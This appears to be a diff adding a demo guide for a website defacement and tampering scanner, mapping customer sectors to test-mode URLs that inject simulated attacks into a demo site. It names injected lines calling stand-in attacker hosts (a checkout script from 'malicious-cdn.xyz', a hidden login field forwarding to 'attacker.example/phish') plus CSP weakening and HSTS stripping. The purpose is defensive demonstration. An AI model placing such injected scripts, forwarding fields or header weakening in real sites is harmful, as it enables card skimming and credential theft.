@@ -1,0 +1,143 @@
+Customer-Wise Demo Replace Guide (Defacement L1-L6)
+Site: https://site2.cyber-shieldpro.com/
+
+How to use:
+1) Keep clean baseline URL first (without ?test=...)
+2) Run baseline scan
+3) Use attack URL with test mode
+4) Run manual scan with selected layers
+
+----------------------------------------------------------------
+1) BANKS / NBFC / INSURANCE (Payment Integrity)
+----------------------------------------------------------------
+Primary layers: L1 + L5 (+L2 optional)
+Page to use: /payment
+
+Replace (URL):
+- From: https://site2.cyber-shieldpro.com/payment
+- To:   https://site2.cyber-shieldpro.com/payment?test=l5_new_script
+
+What changes in code:
+- Adds <script src="https://malicious-cdn.xyz/checkout-hook.js"></script>
+- File: templates/payment.html
+
+Optional second trigger:
+- From: /payment
+- To:   /payment?test=l1_form_hijack
+
+----------------------------------------------------------------
+2) ECOMMERCE / D2C (Checkout Hijack Story)
+----------------------------------------------------------------
+Primary layers: L1 + L5 + L4
+Page to use: /payment
+
+Replace (URL):
+- From: https://site2.cyber-shieldpro.com/payment
+- To:   https://site2.cyber-shieldpro.com/payment?test=l1_form_hijack
+
+Then replace again:
+- From: /payment?test=l1_form_hijack
+- To:   /payment?test=l4_text_deface
+
+What changes in code:
+- Hidden attacker form action injection
+- Defaced payment warning text
+
+----------------------------------------------------------------
+3) GOVERNMENT / PSU (Homepage Defacement)
+----------------------------------------------------------------
+Primary layers: L2 + L4 + L1
+Page to use: /
+
+Replace (URL):
+- From: https://site2.cyber-shieldpro.com/
+- To:   https://site2.cyber-shieldpro.com/?test=l2_banner_swap
+
+Then replace:
+- From: /?test=l2_banner_swap
+- To:   /?test=l4_text_deface
+
+What changes in code:
+- Visual banner swap block
+- Defacement text block
+- File: templates/index.html
+
+----------------------------------------------------------------
+4) MEDIA / NEWS (Multilingual Tamper)
+----------------------------------------------------------------
+Primary layers: L4 + L2
+Page to use: /
+
+Replace (URL):
+- From: https://site2.cyber-shieldpro.com/
+- To:   https://site2.cyber-shieldpro.com/?test=l4_multilingual_deface
+
+What changes in code:
+- English + Hindi defacement message block
+- File: templates/index.html
+
+----------------------------------------------------------------
+5) HEALTHCARE (Portal/Login Tamper)
+----------------------------------------------------------------
+Primary layers: L1 + L4
+Page to use: /login
+
+Replace (URL):
+- From: https://site2.cyber-shieldpro.com/login
+- To:   https://site2.cyber-shieldpro.com/login?test=l1_login_dom_tamper
+
+What changes in code:
+- Hidden login tamper field forward_to=http://attacker.example/phish
+- File: templates/login.html
+
+----------------------------------------------------------------
+6) SAAS / ENTERPRISE (Infra Drift)
+----------------------------------------------------------------
+Primary layers: L6
+Page to use: /about or /login
+
+Replace (URL) for CSP drift:
+- From: https://site2.cyber-shieldpro.com/about
+- To:   https://site2.cyber-shieldpro.com/about?test=l6_csp_weaken
+
+Replace (URL) for HSTS strip:
+- From: https://site2.cyber-shieldpro.com/about
+- To:   https://site2.cyber-shieldpro.com/about?test=l6_hsts_strip
+
+Optional infra markers:
+- /about?test=l6_dns_marker
+- /about?test=l6_ssl_marker
+- /about?test=l6_mx_marker
+
+What changes in code:
+- Middleware adds weak CSP only when test=l6_csp_weaken
+- Middleware removes HSTS only when test=l6_hsts_strip
+- Files: main.py, templates/about.html, templates/login.html, templates/index.html
+
+----------------------------------------------------------------
+7) SIGNATURE TEST (L3)
+----------------------------------------------------------------
+Use only when specifically showing signature/YARA behavior.
+
+Replace (URL):
+- From: https://site2.cyber-shieldpro.com/payment
+- To:   https://site2.cyber-shieldpro.com/payment?test=l3_signature_payload
+
+Or homepage:
+- https://site2.cyber-shieldpro.com/?test=l3_signature_payload
+
+----------------------------------------------------------------
+Recommended Layer Selection In Manual Scan
+----------------------------------------------------------------
+- Banks/NBFC/Insurance: L1, L5, L2, L6
+- Ecommerce: L1, L5, L4
+- Government/PSU: L1, L2, L4, L6
+- Media: L2, L4
+- Healthcare: L1, L4
+- SaaS: L6, L1
+
+----------------------------------------------------------------
+Important
+----------------------------------------------------------------
+- Baseline always on clean URL (no test param).
+- Trigger only one test mode at a time for clear demo output.
